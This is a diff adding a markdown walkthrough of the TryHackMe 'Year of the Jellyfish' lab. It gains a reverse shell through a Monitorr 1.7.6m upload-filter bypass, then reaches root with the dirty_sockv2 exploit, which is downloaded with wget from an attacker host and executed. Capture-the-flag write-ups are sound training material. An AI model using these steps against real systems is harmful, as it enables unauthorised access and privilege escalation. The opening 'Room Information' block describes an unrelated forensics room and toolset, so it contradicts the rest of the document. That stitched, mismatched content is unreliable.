@@ -1,1 +1,151 @@
 
+# TryHackMe: Year of the Jellyfish - Walkthrough
+
+![Room Banner](PoC/5dbea226085ab6182a2ee0f7-1785252041755.png)
+
+## 📋 Room Information
+- **Platform:** TryHackMe
+- **Room Name:**  Year of the Jellyfish
+- **Difficulty:** Hard
+- **Category / Domain:** Digital Forensics / Cryptography
+- **Author:** MD.SYFUL HAQUE
+- **Tools Used:** `impacket-secretsdump`, `hashcat`, `impacket-dpapi` / `dpapick3`, `cryptsetup` / `VeraCrypt`
+
+
+
+
+## 📋 Room Overview
+* **Platform:** TryHackMe
+* **Room Name:** Year of the Jellyfish
+* **Difficulty:** Hard (Linux)
+* **Key Vulnerabilities:** Monitorr 1.7.6m Unauthenticated RCE (CVE-2020-28871) & Snapd `dirty_sockv2` Privilege Escalation (CVE-2019-7304)
+
+---
+
+## 🔍 1. Reconnaissance & Enumeration
+
+### Nmap Scan
+Start by scanning the target machine for open ports and running services using `nmap`:
+
+```bash
+nmap -sC -sV -p- -T4 <TARGET-IP> -oN nmap_scan.txt
+```
+
+![Figure 1](PoC/figure1_nmap_scan.png)
+*Figure 1: Nmap full port scan showing open services including HTTP/HTTPS, Jellyfin, and SSH.*
+
+**Scan Results:**
+* `21/tcp` - FTP (vsftpd 3.0.3)
+* `22/tcp` - SSH (OpenSSH 5.9p1)
+* `80/tcp` - HTTP (Apache httpd 2.4.29 -> redirects to HTTPS)
+* `443/tcp` - HTTPS (Apache httpd 2.4.49 - Self-signed SSL Certificate)
+* `8000/tcp` - HTTP-alt
+* `8096/tcp` - HTTP (Jellyfin)
+* `22222/tcp` - SSH (OpenSSH 7.6p1)
+
+### SSL Certificate & Subdomain Enumeration
+Inspecting the SSL certificate on port `443` reveals several subdomains under the Subject Alternate Names (SAN) field. Add them to `/etc/hosts`:
+
+```bash
+echo "<TARGET-IP> robyns-petshop.thm dev.robyns-petshop.thm beta.robyns-petshop.thm monitorr.robyns-petshop.thm" | sudo tee -a /etc/hosts
+```
+
+![Figure 2](PoC/figure2_ssl_subdomains.png)
+*Figure 2: Discovering virtual hosts from the SSL certificate SAN entries and updating `/etc/hosts`.*
+
+---
+
+## 💥 2. Initial Access (Monitorr RCE)
+
+Navigating to `https://monitorr.robyns-petshop.thm` reveals an instance of **Monitorr 1.7.6m**, which is vulnerable to Unauthenticated Remote Code Execution (RCE).
+
+![Figure 3](PoC/figure3_monitorr_dashboard.png)
+*Figure 3: Monitorr 1.7.6m web interface hosted on `monitorr.robyns-petshop.thm`.*
+
+### Exploitation Steps (Filter Bypass & Reverse Shell)
+1. Bypass the initial verification check by setting the `isHuman=1` cookie and ignoring SSL certificate warnings (`verify=False`).
+2. Upload a PHP reverse shell to the `/assets/php/upload.php` endpoint by bypassing file upload restrictions using double extensions (e.g., `shell.php.png` or uppercase `.pHtml`) combined with GIF magic bytes (`GIF8a;`).
+
+![Figure 4](PoC/figure4_upload_bypass.png)
+*Figure 4: Uploading the malicious PHP reverse shell payload by bypassing extension and magic-byte filters.*
+
+3. Start a Netcat listener on the attacker machine and trigger the uploaded payload to gain a reverse shell as `www-data`:
+
+```bash
+nc -lvnp 4444
+```
+
+![Figure 5](PoC/figure5_reverse_shell.png)
+*Figure 5: Receiving the reverse shell connection as `www-data` on the Netcat listener.*
+
+### Shell Stabilization & Flag 1
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+```
+
+![Figure 6](PoC/figure6_flag1.png)
+*Figure 6: Stabilizing the TTY shell and retrieving `Flag 1`.*
+
+---
+
+## 👑 3. Privilege Escalation (Root)
+
+Enumerate SUID/SGID binaries on the target machine:
+
+```bash
+find / -user root -perm -6000 -exec ls -ldb {} \; 2>/dev/null
+```
+
+The output highlights `/usr/lib/snapd/snap-confine`. Check the installed `snap` version:
+
+```bash
+snap --version
+# snap 2.32.5+18.04
+# snapd 2.32.5+18.04
+```
+
+![Figure 7](PoC/figure7_suid_snap_version.png)
+*Figure 7: Identifying SUID `snap-confine` and confirming vulnerable `snapd` version `2.32.5+18.04`.*
+
+### Dirty Sock v2 Exploit
+This outdated version of `snapd` is vulnerable to the **dirty_sockv2** (CVE-2019-7304) local privilege escalation vulnerability.
+
+1. Transfer the `dirty_sockv2.py` exploit from the attacker machine to `/dev/shm` on the target:
+
+```bash
+# Attacker Machine
+python3 -m http.server 8000
+
+# Target Machine
+cd /dev/shm
+wget http://<ATTACKER-IP>:8000/dirty_sockv2.py
+```
+
+2. Execute the script to create a new local user named `dirty_sock` with `sudo` privileges (password: `dirty_sock`):
+
+```bash
+python3 dirty_sockv2.py
+su dirty_sock
+sudo su
+```
+
+![Figure 8](PoC/figure8_dirty_sock_privesc.png)
+*Figure 8: Running `dirty_sockv2.py` to escalate privileges to `root`.*
+
+3. Once elevated to `root`, read the final flag from `/root/root.txt`:
+
+```bash
+cat /root/root.txt
+```
+
+![Figure 9](PoC/figure9_root_flag.png)
+*Figure 9: Reading the final `root.txt` flag.*
+
+---
+
+## 🛠️ Tools Used
+* **Nmap** (Port Scanning & Service Enumeration)
+* **Burp Suite / Python** (Web Exploitation & File Upload Bypass)
+* **Netcat** (Reverse Shell Listener)
+* **dirty_sockv2** (Privilege Escalation Exploit)
